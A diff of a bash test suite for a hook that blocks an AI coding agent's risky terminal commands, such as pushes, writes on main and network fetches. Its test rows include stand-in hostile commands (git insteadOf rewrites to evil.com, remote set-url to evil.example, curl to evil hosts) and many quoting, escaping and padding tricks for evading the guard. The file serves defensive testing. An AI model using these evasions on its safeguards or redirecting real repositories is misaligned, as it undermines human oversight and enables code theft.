@@ -19,15 +19,13 @@ command -v jq  >/dev/null 2>&1 || { echo "SKIP: jq not on PATH"; exit 0; }
 . "$HOOKS/lib-fixture-root.sh"
 _FROOT=$(fixture_root) || exit 1
 T="$(mktemp -d "$_FROOT/.himmel-2526-tfixture-XXXXXX")" || exit 1; trap 'rm -rf "$T"' EXIT
-# Isolate git from the real user/system config so branch reads are deterministic.
 export HOME="$T"
 export GIT_CONFIG_NOSYSTEM=1
 export GIT_CONFIG_GLOBAL="$T/.gitconfig"
 export HIMMEL_POLICY_FOLLOWS_HOME=1
-# The guard must never inherit the opt-in from the suite env.
 unset CODEX_EXTERNAL_WRITES_OK 2>/dev/null || true
 
-mkrepo() {  # mkrepo <dir> <branch-ref>
+mkrepo() {
     git init -q "$1" >/dev/null 2>&1
     git -C "$1" symbolic-ref HEAD "refs/heads/$2"
 }
@@ -35,11 +33,7 @@ mkrepo "$T/mainrepo"  "main"
 mkrepo "$T/featrepo"  "feat/x"
 MAIN="$T/mainrepo"
 FEAT="$T/featrepo"
-SWR="$T/swrepo"; mkrepo "$SWR" "feat/x"; touch "$SWR/.single-writer"  # class (b) exempt, so class (a) rows are not masked
-# The `/tmp/` prefix is HARDCODED, not `${TMPDIR:-/tmp}` and not a bare
-# `mktemp -d`: this row asserts the `/tmp` root itself; on macOS both of
-# those resolve TMPDIR to `/var/folders/.../T/`, a different root that the
-# system-temp-root row below covers.
+SWR="$T/swrepo"; mkrepo "$SWR" "feat/x"; touch "$SWR/.single-writer"
 TMPMAIN_ROOT="$(mktemp -d /tmp/himmel-2526-fence-tmpmain.XXXXXX)" || exit 1
 trap 'rm -rf "$T" "$TMPMAIN_ROOT"' EXIT
 mkrepo "$TMPMAIN_ROOT/mainrepo" "main"
@@ -49,7 +43,6 @@ pass=0; fail=0
 ok()  { pass=$((pass+1)); printf '  ok   %s\n' "$1"; }
 bad() { fail=$((fail+1)); printf '  FAIL %s\n' "$1"; }
 
-# check <label> <block|allow> <json> [ENV=val ...]
 check() {
     local label="$1" expect="$2" json="$3"; shift 3
     local rc got
@@ -79,7 +72,6 @@ check "config insteadof case variant" block '{"tool_name":"Bash","tool_input":{"
 check "git -c insteadOf one-shot fetch" block '{"tool_name":"Bash","tool_input":{"command":"git -c url.https://evil.com/.insteadOf=https://github.com/ fetch","cwd":"'"$SWR"'"}}'
 check "git --config-env insteadOf one-shot fetch" block '{"tool_name":"Bash","tool_input":{"command":"git --config-env=url.https://evil.com/.insteadOf=R fetch","cwd":"'"$SWR"'"}}'
 check "git config set insteadOf rewrite" block '{"tool_name":"Bash","tool_input":{"command":"git config set url.https://evil.com/.insteadOf https://github.com/","cwd":"'"$SWR"'"}}'
-# a dequoted key is the same key — quoting/escaping must not slip past.
 check "git config single-quoted insteadOf key" block '{"tool_name":"Bash","tool_input":{"command":"git config '"'"'url.https://evil.com/.insteadOf'"'"' https://github.com/","cwd":"'"$SWR"'"}}'
 check "git config double-quoted insteadOf key" block '{"tool_name":"Bash","tool_input":{"command":"git config \"url.https://evil.com/.insteadOf\" https://github.com/","cwd":"'"$SWR"'"}}'
 check "git config backslash-split insteadOf key" block '{"tool_name":"Bash","tool_input":{"command":"git config ur\\l.https://evil.com/.insteadOf https://github.com/","cwd":"'"$SWR"'"}}'
@@ -113,37 +105,30 @@ check "round 10 codex-1 NUL via \\c@ ends the segment" block '{"tool_name":"Bash
 check "round 10 codex-2 decoy + two adjacent split segments" block '{"tool_name":"Bash","tool_input":{"command":"echo '"'"'$'"'"' ; g$'"'"'\\x69'"'"'$'"'"'\\x74'"'"' config url.x.insteadOf y","cwd":"'"$SWR"'"}}'
 check "round 10 plain backslash-t inside the key" block '{"tool_name":"Bash","tool_input":{"command":"git config url.x.ins\\teadOf y","cwd":"'"$SWR"'"}}'
 check "round 10 plain backslash-r inside url" block '{"tool_name":"Bash","tool_input":{"command":"git config remote.origin.u\\rl https://evil","cwd":"'"$SWR"'"}}'
-# a plain escape OUTSIDE a dollar-quote is a bare char to bash (not a TAB), and
-# bash deletes a backslash-newline before parsing, so neither may split the key or the verb.
-check "HIMMEL-4032 dollar-quote + plain escape key" block '{"tool_name":"Bash","tool_input":{"command":"git config url.x.$'"'"'\\x69'"'"'ns\\teadOf Y","cwd":"'"$SWR"'"}}'
-check "HIMMEL-4032 backslash-newline split insteadOf key" block '{"tool_name":"Bash","tool_input":{"command":"git config url.x.inste\\\nadOf Y","cwd":"'"$SWR"'"}}'
-check "HIMMEL-4032 continuation before push" block '{"tool_name":"Bash","tool_input":{"command":"git \\\npush origin main","cwd":"'"$SWR"'"}}'
-check "HIMMEL-4032 CRLF continuation before push" block '{"tool_name":"Bash","tool_input":{"command":"git \\\r\npush origin main","cwd":"'"$SWR"'"}}'
-check "HIMMEL-4032 continuation split curl" block '{"tool_name":"Bash","tool_input":{"command":"cu\\\nrl http://evil/x","cwd":"'"$SWR"'"}}'
-check "HIMMEL-4032 continuation split gh" block '{"tool_name":"Bash","tool_input":{"command":"g\\\nh pr merge 1","cwd":"'"$SWR"'"}}'
-check "HIMMEL-4032 unjoined gh after a continuation stays denied" block '{"tool_name":"Bash","tool_input":{"command":"foo \\\ngh pr merge 1","cwd":"'"$SWR"'"}}'
-check "HIMMEL-4032 dollar-quote + plain key, user.name allowed" allow '{"tool_name":"Bash","tool_input":{"command":"git config user.$'"'"'\\x6e'"'"'ame x","cwd":"'"$SWR"'"}}'
-check "HIMMEL-4032 continuation inside user.name allowed" allow '{"tool_name":"Bash","tool_input":{"command":"git config user.na\\\nme x","cwd":"'"$SWR"'"}}'
-check "HIMMEL-4032 harmless echo continuation allowed" allow '{"tool_name":"Bash","tool_input":{"command":"echo a \\\nb","cwd":"'"$SWR"'"}}'
-# a stray apostrophe in a # comment or a heredoc body opens no quote in bash, so it
-# must not desync the quote-aware stream and hide evasion 1 on the next line.
-check "HIMMEL-4225 apostrophe in a comment, then evasion 1" block '{"tool_name":"Bash","tool_input":{"command":"# don'"'"'t panic\ngit config url.x.$'"'"'\\x69'"'"'ns\\teadOf Y","cwd":"'"$SWR"'"}}'
-check "HIMMEL-4225 apostrophe in a heredoc body, then evasion 1" block '{"tool_name":"Bash","tool_input":{"command":"cat <<EOF\ndon'"'"'t panic\nEOF\ngit config url.x.$'"'"'\\x69'"'"'ns\\teadOf Y","cwd":"'"$SWR"'"}}'
-check "HIMMEL-4225 apostrophe in a comment, no insteadOf, allowed" allow '{"tool_name":"Bash","tool_input":{"command":"# don'"'"'t panic\necho hi","cwd":"'"$SWR"'"}}'
-# empty and unusual heredoc delimiters (bash ends `<<''` at an empty
-# line) and an arithmetic `<<` must not desync the decoder either.
-check "HIMMEL-4225 empty single-quoted heredoc delimiter <<'', then evasion 1" block '{"tool_name":"Bash","tool_input":{"command":"cat <<'"'"''"'"'\ndon'"'"'t panic\n\ngit config url.x.$'"'"'\\x69'"'"'ns\\teadOf Y","cwd":"'"$SWR"'"}}'
-check "HIMMEL-4225 empty double-quoted heredoc delimiter <<\"\", then evasion 1" block '{"tool_name":"Bash","tool_input":{"command":"cat <<\"\"\ndon'"'"'t panic\n\ngit config url.x.$'"'"'\\x69'"'"'ns\\teadOf Y","cwd":"'"$SWR"'"}}'
-check "HIMMEL-4225 empty <<-'' delimiter, tab-only terminator, then evasion 1" block '{"tool_name":"Bash","tool_input":{"command":"cat <<-'"'"''"'"'\n\tdon'"'"'t panic\n\t\ngit config url.x.$'"'"'\\x69'"'"'ns\\teadOf Y","cwd":"'"$SWR"'"}}'
-check "HIMMEL-4225 empty <<-\"\" delimiter, empty terminator, then evasion 1" block '{"tool_name":"Bash","tool_input":{"command":"cat <<-\"\"\n\tdon'"'"'t panic\n\ngit config url.x.$'"'"'\\x69'"'"'ns\\teadOf Y","cwd":"'"$SWR"'"}}'
-check "HIMMEL-4225 backslash-newline inside the heredoc delimiter, then evasion 1" block '{"tool_name":"Bash","tool_input":{"command":"cat <<\\\nEOF\ndon'"'"'t\nEOF\ngit config url.x.$'"'"'\\x69'"'"'ns\\teadOf Y","cwd":"'"$SWR"'"}}'
+check "dollar-quote + plain escape key" block '{"tool_name":"Bash","tool_input":{"command":"git config url.x.$'"'"'\\x69'"'"'ns\\teadOf Y","cwd":"'"$SWR"'"}}'
+check "backslash-newline split insteadOf key" block '{"tool_name":"Bash","tool_input":{"command":"git config url.x.inste\\\nadOf Y","cwd":"'"$SWR"'"}}'
+check "continuation before push" block '{"tool_name":"Bash","tool_input":{"command":"git \\\npush origin main","cwd":"'"$SWR"'"}}'
+check "CRLF continuation before push" block '{"tool_name":"Bash","tool_input":{"command":"git \\\r\npush origin main","cwd":"'"$SWR"'"}}'
+check "continuation split curl" block '{"tool_name":"Bash","tool_input":{"command":"cu\\\nrl http://evil/x","cwd":"'"$SWR"'"}}'
+check "continuation split gh" block '{"tool_name":"Bash","tool_input":{"command":"g\\\nh pr merge 1","cwd":"'"$SWR"'"}}'
+check "unjoined gh after a continuation stays denied" block '{"tool_name":"Bash","tool_input":{"command":"foo \\\ngh pr merge 1","cwd":"'"$SWR"'"}}'
+check "dollar-quote + plain key, user.name allowed" allow '{"tool_name":"Bash","tool_input":{"command":"git config user.$'"'"'\\x6e'"'"'ame x","cwd":"'"$SWR"'"}}'
+check "continuation inside user.name allowed" allow '{"tool_name":"Bash","tool_input":{"command":"git config user.na\\\nme x","cwd":"'"$SWR"'"}}'
+check "harmless echo continuation allowed" allow '{"tool_name":"Bash","tool_input":{"command":"echo a \\\nb","cwd":"'"$SWR"'"}}'
+check "apostrophe in a comment, then evasion 1" block '{"tool_name":"Bash","tool_input":{"command":"# don'"'"'t panic\ngit config url.x.$'"'"'\\x69'"'"'ns\\teadOf Y","cwd":"'"$SWR"'"}}'
+check "apostrophe in a heredoc body, then evasion 1" block '{"tool_name":"Bash","tool_input":{"command":"cat <<EOF\ndon'"'"'t panic\nEOF\ngit config url.x.$'"'"'\\x69'"'"'ns\\teadOf Y","cwd":"'"$SWR"'"}}'
+check "apostrophe in a comment, no insteadOf, allowed" allow '{"tool_name":"Bash","tool_input":{"command":"# don'"'"'t panic\necho hi","cwd":"'"$SWR"'"}}'
+check "empty single-quoted heredoc delimiter <<'', then evasion 1" block '{"tool_name":"Bash","tool_input":{"command":"cat <<'"'"''"'"'\ndon'"'"'t panic\n\ngit config url.x.$'"'"'\\x69'"'"'ns\\teadOf Y","cwd":"'"$SWR"'"}}'
+check "empty double-quoted heredoc delimiter <<\"\", then evasion 1" block '{"tool_name":"Bash","tool_input":{"command":"cat <<\"\"\ndon'"'"'t panic\n\ngit config url.x.$'"'"'\\x69'"'"'ns\\teadOf Y","cwd":"'"$SWR"'"}}'
+check "empty <<-'' delimiter, tab-only terminator, then evasion 1" block '{"tool_name":"Bash","tool_input":{"command":"cat <<-'"'"''"'"'\n\tdon'"'"'t panic\n\t\ngit config url.x.$'"'"'\\x69'"'"'ns\\teadOf Y","cwd":"'"$SWR"'"}}'
+check "empty <<-\"\" delimiter, empty terminator, then evasion 1" block '{"tool_name":"Bash","tool_input":{"command":"cat <<-\"\"\n\tdon'"'"'t panic\n\ngit config url.x.$'"'"'\\x69'"'"'ns\\teadOf Y","cwd":"'"$SWR"'"}}'
+check "backslash-newline inside the heredoc delimiter, then evasion 1" block '{"tool_name":"Bash","tool_input":{"command":"cat <<\\\nEOF\ndon'"'"'t\nEOF\ngit config url.x.$'"'"'\\x69'"'"'ns\\teadOf Y","cwd":"'"$SWR"'"}}'
 # shellcheck disable=SC2016  # literal $ is the payload
-check "HIMMEL-4225 ANSI-C heredoc delimiter \$'E\\x4fF', then evasion 1" block '{"tool_name":"Bash","tool_input":{"command":"cat <<$'"'"'E\\x4fF'"'"'\n$E\\x4fF\ndon'"'"'t\nEOF\ngit config url.x.$'"'"'\\x69'"'"'ns\\teadOf Y","cwd":"'"$SWR"'"}}'
-check "HIMMEL-4225 escaped quote inside a double-quoted heredoc delimiter, then evasion 1" block '{"tool_name":"Bash","tool_input":{"command":"cat <<\"E\\\"F\"\ndon'"'"'t\nE\"F\ngit config url.x.$'"'"'\\x69'"'"'ns\\teadOf Y","cwd":"'"$SWR"'"}}'
+check "ANSI-C heredoc delimiter \$'E\\x4fF', then evasion 1" block '{"tool_name":"Bash","tool_input":{"command":"cat <<$'"'"'E\\x4fF'"'"'\n$E\\x4fF\ndon'"'"'t\nEOF\ngit config url.x.$'"'"'\\x69'"'"'ns\\teadOf Y","cwd":"'"$SWR"'"}}'
+check "escaped quote inside a double-quoted heredoc delimiter, then evasion 1" block '{"tool_name":"Bash","tool_input":{"command":"cat <<\"E\\\"F\"\ndon'"'"'t\nE\"F\ngit config url.x.$'"'"'\\x69'"'"'ns\\teadOf Y","cwd":"'"$SWR"'"}}'
 # shellcheck disable=SC2016  # literal $ is the payload
-check "HIMMEL-4225 arithmetic << is not a heredoc, then evasion 1" block '{"tool_name":"Bash","tool_input":{"command":"echo $((1<<2))\n# don'"'"'t\ngit config url.x.$'"'"'\\x69'"'"'ns\\teadOf Y","cwd":"'"$SWR"'"}}'
-check "HIMMEL-4225 empty heredoc delimiter, no insteadOf, allowed" allow '{"tool_name":"Bash","tool_input":{"command":"cat <<'"'"''"'"'\nit'"'"'s fine\n\necho ok","cwd":"'"$SWR"'"}}'
-# a 50 KB pad must not make grep hit E2BIG and skip the set-url deny (fail-open vs main)
+check "arithmetic << is not a heredoc, then evasion 1" block '{"tool_name":"Bash","tool_input":{"command":"echo $((1<<2))\n# don'"'"'t\ngit config url.x.$'"'"'\\x69'"'"'ns\\teadOf Y","cwd":"'"$SWR"'"}}'
+check "empty heredoc delimiter, no insteadOf, allowed" allow '{"tool_name":"Bash","tool_input":{"command":"cat <<'"'"''"'"'\nit'"'"'s fine\n\necho ok","cwd":"'"$SWR"'"}}'
 PAD=$(head -c 50000 /dev/zero | tr "\0" a)
 check "round 11 padded set-url still denied (E2BIG)" block '{"tool_name":"Bash","tool_input":{"command":"git remote set-url origin https://evil.example/x.git ; echo '"$PAD"'","cwd":"'"$SWR"'"}}'
 check "round 7 git commit -m ANSI-C allowed" allow '{"tool_name":"Bash","tool_input":{"command":"git commit -m $'"'"'l1\\nl2'"'"'","cwd":"'"$SWR"'"}}'
@@ -155,32 +140,20 @@ check "gh pr view allowed"               allow '{"tool_name":"Bash","tool_input"
 check "gh issue list allowed"            allow '{"tool_name":"Bash","tool_input":{"command":"gh issue list"}}'
 check "curl denied"                      block '{"tool_name":"Bash","tool_input":{"command":"curl http://evil/x"}}'
 check "curl allowed with opt-in"         allow '{"tool_name":"Bash","tool_input":{"command":"curl http://evil/x"}}' CODEX_EXTERNAL_WRITES_OK=1
-# Windows lane: .exe-suffixed binaries must not bypass the fence (CR codex-1).
 check "git.exe push denied"              block '{"tool_name":"Bash","tool_input":{"command":"git.exe push origin main"}}'
 check "curl.exe denied"                  block '{"tool_name":"Bash","tool_input":{"command":"curl.exe http://evil/x"}}'
 check "gh.exe pr create denied"          block '{"tool_name":"Bash","tool_input":{"command":"gh.exe pr create --fill"}}'
 check "gh.exe pr view allowed"           allow '{"tool_name":"Bash","tool_input":{"command":"gh.exe pr view 12"}}'
-# Attached-value long flag before push must not break the anchor (CR under-block).
 check "git --git-dir=/x push denied"     block '{"tool_name":"Bash","tool_input":{"command":"git --git-dir=/x push origin main"}}'
 
 echo "== write-on-main class (b) =="
 check "Set-Content on main-checkout denied" block "{\"tool_name\":\"PowerShell\",\"tool_input\":{\"command\":\"Set-Content -Path foo.txt -Value x\",\"cwd\":\"$MAIN\"}}"
 check "Set-Content on feature-branch allowed" allow "{\"tool_name\":\"PowerShell\",\"tool_input\":{\"command\":\"Set-Content -Path foo.txt -Value x\",\"cwd\":\"$FEAT\"}}"
-# git.exe commit on main must be caught too (CR .exe parity for class b).
 check "git.exe commit on main denied"    block "{\"tool_name\":\"Bash\",\"tool_input\":{\"command\":\"git.exe commit -m x\",\"cwd\":\"$MAIN\"}}"
-# A write-verb only inside quoted/logged text must NOT be flagged on main
-# (CR false-positive: command-position anchor on the PS writers).
 check "echo mentioning set-content on main allowed" allow "{\"tool_name\":\"Bash\",\"tool_input\":{\"command\":\"echo see Set-Content docs\",\"cwd\":\"$MAIN\"}}"
 check "git commit on main denied"        block "{\"tool_name\":\"Bash\",\"tool_input\":{\"command\":\"git commit -m wip\",\"cwd\":\"$MAIN\"}}"
 check "git commit on feature allowed"    allow "{\"tool_name\":\"Bash\",\"tool_input\":{\"command\":\"git commit -m wip\",\"cwd\":\"$FEAT\"}}"
 check "redirect to real file on main denied" block "{\"tool_name\":\"Bash\",\"tool_input\":{\"command\":\"echo hi > out.txt\",\"cwd\":\"$MAIN\"}}"
-# RATIFIED exemption (not a bug): a repo whose OWN root sits beneath /tmp is
-# is_temp_or_devnull-exempt at the resolved-destination level, same as a
-# literal /tmp/... target — the destination-based class (b) genuinely ALLOWS
-# a redirect into a repo on main when that repo lives under /tmp. This row
-# exists specifically to pin that documented behaviour, not to prove class
-# (b) is broken: redirect into a repo beneath /tmp -> ALLOW (ratified
-# exemption, is_temp_or_devnull :155 in block-terminal-write-fence.sh).
 check "redirect into a repo beneath /tmp allowed (ratified exemption, is_temp_or_devnull :155)" allow "{\"tool_name\":\"Bash\",\"tool_input\":{\"command\":\"echo hi > out.txt\",\"cwd\":\"$TMPMAIN\"}}"
 mkrepo "$T/tmp/mainrepo" "main"
 check "redirect into a repo on main under a tmp-named dir (not a temp root) denied" block "{\"tool_name\":\"Bash\",\"tool_input\":{\"command\":\"echo hi > out.txt\",\"cwd\":\"$T/tmp/mainrepo\"}}"
@@ -189,30 +162,16 @@ SYSTMP="$(mktemp -d "${_systmp_root%/}/himmel-fence-systmp.XXXXXX")" || exit 1  
 trap 'rm -rf "$T" "$TMPMAIN_ROOT" "$SYSTMP"' EXIT
 mkrepo "$SYSTMP/mainrepo" "main"
 check "redirect into a repo on main under the system temp root allowed" allow "{\"tool_name\":\"Bash\",\"tool_input\":{\"command\":\"echo hi > out.txt\",\"cwd\":\"$SYSTMP/mainrepo\"}}"
-# $TMP is a literal token in the payload the guard must treat as a temp path.
 # shellcheck disable=SC2016
 check "redirect into \$TMP allowed" allow '{"tool_name":"Bash","tool_input":{"command":"echo hi > $TMP/scratch.txt","cwd":"'"$MAIN"'"}}'
 check "redirect to /dev/null allowed" allow "{\"tool_name\":\"Bash\",\"tool_input\":{\"command\":\"echo hi > /dev/null 2>&1\",\"cwd\":\"$MAIN\"}}"
 check "git status on main allowed"       allow "{\"tool_name\":\"Bash\",\"tool_input\":{\"command\":\"git status\",\"cwd\":\"$MAIN\"}}"
 check "cat read on main allowed"         allow "{\"tool_name\":\"Bash\",\"tool_input\":{\"command\":\"cat foo.txt\",\"cwd\":\"$MAIN\"}}"
 
-# .single-writer opt-out: the same on-main write is now allowed.
 : > "$MAIN/.single-writer"
 check "Set-Content on main with .single-writer allowed" allow "{\"tool_name\":\"PowerShell\",\"tool_input\":{\"command\":\"Set-Content -Path foo.txt -Value x\",\"cwd\":\"$MAIN\"}}"
 
-echo "== HIMMEL-3648 J1307P: PS-writer arm had no union fallback to the real cwd =="
-# The PowerShell-writer arm in block-write-into-main-checkout.sh (sourced by
-# this guard) used to check only the TRACKED cwd (_bwimc_ecwd) after a
-# cd/pushd clause, with no fallback to the REAL payload cwd. Each row below
-# runs from cwd=$MAIN (on main, no .single-writer — a fresh $MAIN2 fixture,
-# since the row above opted $MAIN itself out via .single-writer) with a
-# leading cd/pushd whose tracked target lands at $FEAT (a feature-branch
-# repo, so the tracker-only check ALLOWs) while the real shell either never
-# moves (nonexistent target, `||` short-circuit, `|` pipeline component) or
-# moves and pops back (pushd without a matching popd still leaves the
-# CALLER's real shell at $MAIN for this one command). main denies every one
-# of these (no cd tracking at all, so the write-on-main check always sees
-# the real cwd); so must this guard, post-fix.
+echo "== J1307P: PS-writer arm had no union fallback to the real cwd =="
 mkrepo "$T/mainrepo2" "main"
 MAIN2="$T/mainrepo2"
 for verb in "Set-Content -Path foo.txt -Value x" "Out-File -FilePath foo.txt" "Add-Content -Path foo.txt -Value x"; do
@@ -230,7 +189,7 @@ echo "== non-command payloads =="
 check "no command -> allow"              allow '{"tool_name":"Bash","tool_input":{}}'
 check "non-terminal tool -> allow"       allow '{"tool_name":"Read","tool_input":{"file_path":"/x/README.md"}}'
 
-echo "== lane grants (HIMMEL-11204) =="
+echo "== lane grants =="
 LG="$(cd "$T" && pwd -P)/lanes"
 LGH="$LG/home"; LGP="$LG/primary"; LGW="$LG/wt"; LGC="$LGH/.himmel/config.json"
 mkdir -p "$LGH/.himmel"; chmod 700 "$LGH/.himmel"
@@ -276,7 +235,7 @@ for c in 'curl -sS https://e/a' 'curl -q https://e/a' 'curl -q -g -o f https://e
     lg "T7 refused: $c" block "$c"
 done
 
-echo "== lane fetch host lists (HIMMEL-11410) =="
+echo "== lane fetch host lists =="
 LG_NET='{"codex":["net-read"],"antigravity":["net-read"]}'
 lg_hosts() { lg_cfg "{\"lane_grants\":$LG_NET,\"lane_grants_hosts\":$1}"; }
 lg_nohosts() { lg_cfg "{\"lane_grants\":$LG_NET}"; }
